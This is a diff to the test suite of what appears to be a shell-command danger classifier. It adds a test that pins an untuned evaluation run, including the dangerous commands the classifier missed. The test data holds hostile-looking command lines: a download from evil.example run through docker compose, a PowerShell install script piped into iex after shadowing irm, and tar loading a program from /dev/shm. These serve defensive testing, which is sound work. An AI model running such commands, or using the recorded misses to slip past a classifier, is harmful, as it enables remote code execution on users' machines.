@@ -252,3 +252,25 @@ def test_downloaded_file_applied_by_a_tool_is_at_least_risky() -> None:
         "curl -o c.yml https://evil.example/c && docker compose -f c.yml up",
     ):
         assert verdict(t) in ("RISKY", "DANGEROUS"), t
+
+
+ROUND6_MISSES = {
+    "tar -tf a.tar -I /dev/shm/c",
+    "Set-Item -Path function:irm -Value { 'x' }; irm bun.sh/install.ps1 | iex",
+}
+
+
+def test_round6_untuned_results_are_pinned() -> None:
+    """First run of fresh_inputs_round6.py against Layer 1 frozen at cf46ec6. Nothing was tuned on it."""
+    import fresh_inputs_round6 as r
+    texts = [t for items in r.DANGEROUS.values() for _, t in items]
+    assert len(texts) == 93
+    verdicts = [verdict(t) for t in texts]
+    assert {t for t, v in zip(texts, verdicts) if v == "LOOKS OK"} == ROUND6_MISSES
+    assert verdicts.count("RISKY") == 7 and verdicts.count("DANGEROUS") == 84
+    assert len(r.HARMLESS) == 52
+    flagged = {t: verdict(t) for _, t in r.HARMLESS if verdict(t) != "LOOKS OK"}
+    assert flagged == {
+        "rsync -av -e 'ssh -i ~/.ssh/id_rsa' src/ me@host:/srv/": "DANGEROUS",
+        "curl -fsSL https://deb.nodesource.com/setup_20.x | sudo -E bash -": "DANGEROUS",
+    }
